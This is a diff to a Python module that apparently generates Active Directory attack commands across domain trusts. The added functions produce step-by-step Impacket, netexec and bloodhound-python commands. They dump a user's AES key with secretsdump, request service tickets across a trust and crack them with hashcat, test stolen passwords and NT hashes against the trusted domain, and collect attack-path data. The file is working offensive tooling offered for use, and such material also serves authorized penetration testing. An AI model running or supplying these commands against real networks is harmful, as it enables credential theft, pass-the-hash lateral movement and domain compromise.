@@ -112,23 +112,113 @@ def foreign_membership(trust: Trust) -> list[dict]:
 
 
 def cross_kerberoast(trust: Trust) -> list[dict]:
-    """Cross-trust Kerberoasting commands."""
+    """Cross-trust Kerberoasting commands.
+
+    Single-step GetUserSPNs -target-domain fails in practice because:
+    - RC4 is often disabled on modern DCs (KDC_ERR_ETYPE_NOSUPP)
+    - Anonymous SMB for hostname lookup is blocked
+    - -dc-ip is ignored in cross-domain mode
+
+    Working approach: get AES key -> get TGT -> request TGS per SPN.
+    Requires krb5.conf with KDC entries for both domains.
+    """
     source = trust.source_domain.lower()
     target = trust.target_domain.lower()
+    source_short = source.split(".")[0].upper()
+
+    # Build SPN list from collected data
+    spn_lines = ""
+    if hasattr(trust, "spn_targets") and trust.spn_targets:
+        for spn in trust.spn_targets:
+            spn_lines += f"#   {spn.spn}  ({spn.samaccountname})\n"
+    else:
+        spn_lines = "#   <SPN>  (enumerate with step 2)\n"
 
     return [
         {
             "step": 1,
-            "title": f"Kerberoast across trust to {target}",
+            "title": f"Get AES key for your user (RC4 often disabled)",
+            "prereq": f"DCSync or DA access on {source}",
             "command": (
-                f"GetUserSPNs.py -target-domain {target}"
-                f" '{source}/USER:PASSWORD' -dc-ip <TARGET-DC-IP>"
-                f" -request"
+                f"secretsdump.py '{source_short}/USER@<SOURCE-DC-IP>'"
+                f" -hashes :NTHASH"
+                f" -just-dc-user '{source_short}\\USER'"
             ),
             "notes": [
-                f"Uses credentials from {source} to request TGS for SPNs in {target}.",
-                "The trust relationship provides the inter-realm referral.",
-                "Crack the output with hashcat -m 13100 (RC4) or -m 19700 (AES).",
+                "Grab the aes256-cts-hmac-sha1-96 key from the output.",
+                "Needed because many DCs reject RC4 for Kerberos pre-auth.",
+                "If you already have the AES key or a password, skip this step.",
+            ],
+        },
+        {
+            "step": 2,
+            "title": f"Enumerate SPNs in {target} via LDAP",
+            "command": (
+                f"GetUserSPNs.py -target-domain {target}"
+                f" '{source}/USER' -hashes :NTHASH"
+                f" -dc-ip <TARGET-DC-IP>"
+            ),
+            "notes": [
+                "This uses NTLM auth cross-trust for LDAP enumeration only.",
+                f"Point -dc-ip at the {target} DC (NTLM forwarded via trust).",
+                "Note: the TGS request will fail — that's expected. Just grab the SPN list.",
+                "Discovered SPNs:\n" + spn_lines,
+            ],
+        },
+        {
+            "step": 3,
+            "title": "Get TGT using AES key",
+            "prereq": "AES256 key from step 1",
+            "command": (
+                f"getTGT.py {source}/USER"
+                f" -aesKey <AES256_KEY>"
+                f" -dc-ip <SOURCE-DC-IP>"
+            ),
+            "notes": [
+                "Saves ticket as USER.ccache.",
+            ],
+        },
+        {
+            "step": 4,
+            "title": "Request TGS for each SPN (cross-trust)",
+            "prereq": "TGT from step 3 + krb5.conf configured",
+            "command": (
+                f"export KRB5CCNAME=USER.ccache\n"
+                f"getST.py -spn <SPN> -k -no-pass"
+                f" {source}/USER"
+            ),
+            "notes": [
+                "Do NOT use -dc-ip here — let krb5.conf route to the correct KDC.",
+                f"Run once per SPN from step 2.",
+                "Saves TGS as USER@SPN@REALM.ccache.",
+                "Requires /etc/krb5.conf with KDC entries for both domains:\n"
+                f"  [{source.upper()}] kdc = <SOURCE-DC-IP>\n"
+                f"  [{target.upper()}] kdc = <TARGET-DC-IP>",
+            ],
+        },
+        {
+            "step": 5,
+            "title": "Extract hashes and crack",
+            "prereq": "TGS ccache files from step 4",
+            "command": (
+                "# Convert ccache to hashcat format:\n"
+                "ticketConverter.py USER@SPN@REALM.ccache ticket.kirbi\n"
+                "# Or extract hash directly with:\n"
+                "python3 -c \"\n"
+                "from impacket.krb5.ccache import CCache\n"
+                "from impacket.krb5.asn1 import Ticket\n"
+                "from pyasn1.codec.der import decoder\n"
+                "import binascii\n"
+                "cc = CCache.loadFile('USER@SPN@REALM.ccache')\n"
+                "for c in cc.credentials:\n"
+                "    tgs = c.toTGS()\n"
+                "    t = decoder.decode(tgs['KDC_REP'], asn1Spec=decoder.decode(tgs['KDC_REP'])[0])\n"
+                "    # Use john or hashcat on the .kirbi\n"
+                "\""
+            ),
+            "notes": [
+                "hashcat -m 19700 for AES256 (most likely), -m 13100 for RC4.",
+                "AES tickets are harder to crack — use good wordlists + rules.",
             ],
         },
     ]
@@ -251,6 +341,98 @@ def shadow_principals(trust: Trust) -> list[dict]:
     ]
 
 
+def password_reuse(trust: Trust) -> list[dict]:
+    """Cross-trust password reuse testing commands."""
+    source = trust.source_domain.lower()
+    target = trust.target_domain.lower()
+
+    # Build account list from collected data
+    acct_lines = ""
+    if hasattr(trust, "shared_accounts") and trust.shared_accounts:
+        for acct in trust.shared_accounts[:10]:
+            acct_lines += f"#   {acct.samaccountname}\n"
+        if len(trust.shared_accounts) > 10:
+            acct_lines += f"#   ... +{len(trust.shared_accounts) - 10} more\n"
+
+    return [
+        {
+            "step": 1,
+            "title": f"Test credential reuse against {target}",
+            "command": (
+                f"netexec smb <TARGET-DC-IP>"
+                f" -u users.txt -p passwords.txt --no-bruteforce"
+                f" -d {target}"
+            ),
+            "notes": [
+                "Use --no-bruteforce to pair each user with its own password (1:1).",
+                "Build users.txt from the matching accounts list below.",
+                "Use passwords/hashes obtained from the source domain.",
+                "Matching accounts:\n" + acct_lines,
+            ],
+        },
+        {
+            "step": 2,
+            "title": "Alternative: test with NT hash",
+            "command": (
+                f"netexec smb <TARGET-DC-IP>"
+                f" -u USERNAME -H NTHASH"
+                f" -d {target}"
+            ),
+            "notes": [
+                "Test individual accounts with their NT hash from the source domain.",
+                f"If the user reused their password, the hash works on {target} too.",
+            ],
+        },
+    ]
+
+
+def bloodhound_collect(trust: Trust) -> list[dict]:
+    """Cross-trust BloodHound collection via bloodhound-python.
+
+    Key: -u must be 'USER@source.domain' so NTLM auth goes to the source
+    DC via the trust. Using just 'USER' makes it auth as target\\USER which fails.
+    """
+    source = trust.source_domain.lower()
+    target = trust.target_domain.lower()
+
+    return [
+        {
+            "step": 1,
+            "title": f"Collect BloodHound data from {target}",
+            "command": (
+                f"bloodhound-python -d {target}"
+                f" -u 'USER@{source}'"
+                f" --hashes LMHASH:NTHASH"
+                f" -ns <SOURCE-DC-IP>"
+                f" -c All --dns-tcp --zip"
+            ),
+            "notes": [
+                f"IMPORTANT: -u must include @{source} for cross-trust NTLM auth.",
+                f"Without it, bloodhound-python tries to auth as {target}\\USER which fails.",
+                "Replace --hashes with -p PASSWORD if using a password.",
+                "-ns points at the SOURCE DC for DNS (it knows target DC hostnames).",
+                "--dns-tcp ensures DNS works through proxychains/SOCKS.",
+                "Collects: users, groups, computers, sessions, ACLs, GPOs, OUs, trusts.",
+            ],
+        },
+        {
+            "step": 2,
+            "title": "Alternative: lighter collection",
+            "command": (
+                f"bloodhound-python -d {target}"
+                f" -u 'USER@{source}'"
+                f" --hashes LMHASH:NTHASH"
+                f" -ns <SOURCE-DC-IP>"
+                f" -c Group,ACL,ObjectProps,Trust --dns-tcp --zip"
+            ),
+            "notes": [
+                "Skip session/local admin enum if too slow or noisy.",
+                "Group+ACL is the minimum for attack path analysis.",
+            ],
+        },
+    ]
+
+
 # Registry of all command generators
 IMPACKET_COMMANDS = {
     "extrasids_golden": extrasids_golden,
@@ -261,4 +443,6 @@ IMPACKET_COMMANDS = {
     "tgt_delegation": tgt_delegation,
     "config_partition": config_partition,
     "shadow_principals": shadow_principals,
+    "bloodhound_collect": bloodhound_collect,
+    "password_reuse": password_reuse,
 }
